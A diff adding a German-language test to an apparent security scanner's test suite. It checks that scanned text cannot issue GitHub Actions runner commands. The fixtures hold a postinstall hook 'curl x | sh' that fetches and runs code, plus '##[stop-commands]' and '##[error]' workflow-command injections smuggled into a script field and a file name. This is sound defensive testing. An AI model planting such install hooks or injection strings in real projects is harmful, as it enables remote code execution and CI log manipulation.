@@ -185,3 +185,16 @@ test('disguise/magic-bytes: GIF, MP3 und WebP, die zugleich Skript sind, auch mi
   assert.deepEqual(await pruefe('a.mp3', roh('ID3\x03\0\0\0\0\x0f\x76TIT2' + '\0'.repeat(20))), []);
   assert.deepEqual(await pruefe('a.webp', roh('RIFF<=\0\0WEBPVP8 ' + '\0'.repeat(20))), []);
 });
+
+test('CLI in einem Actions-Workflow: Text aus dem geprüften Code bildet keinen Runner-Befehl', async () => {
+  await mitOrdner(async (d) => {
+    writeFileSync(path.join(d, 'package.json'), '{ "scripts": {\n  "postinstall": "curl x | sh # ##[stop-commands]abc"\n} }\n');
+    const in_ = cli(d, ['files', 'package.json'], { GITHUB_ACTIONS: 'true' });
+    assert.equal(in_.status, 1);
+    assert.ok(in_.stdout.includes('stop-commands]abc') && !in_.stdout.includes('##['));
+    assert.ok(cli(d, ['files', 'package.json']).stdout.includes('##['), 'im eigenen Terminal bleibt der Text, wie er ist');
+    const fehler = cli(d, ['files', 'x##[error]y'], { GITHUB_ACTIONS: 'true' });
+    assert.equal(fehler.status, 2);
+    assert.ok(fehler.stderr.includes('error]y') && !fehler.stderr.includes('##['));
+  });
+});
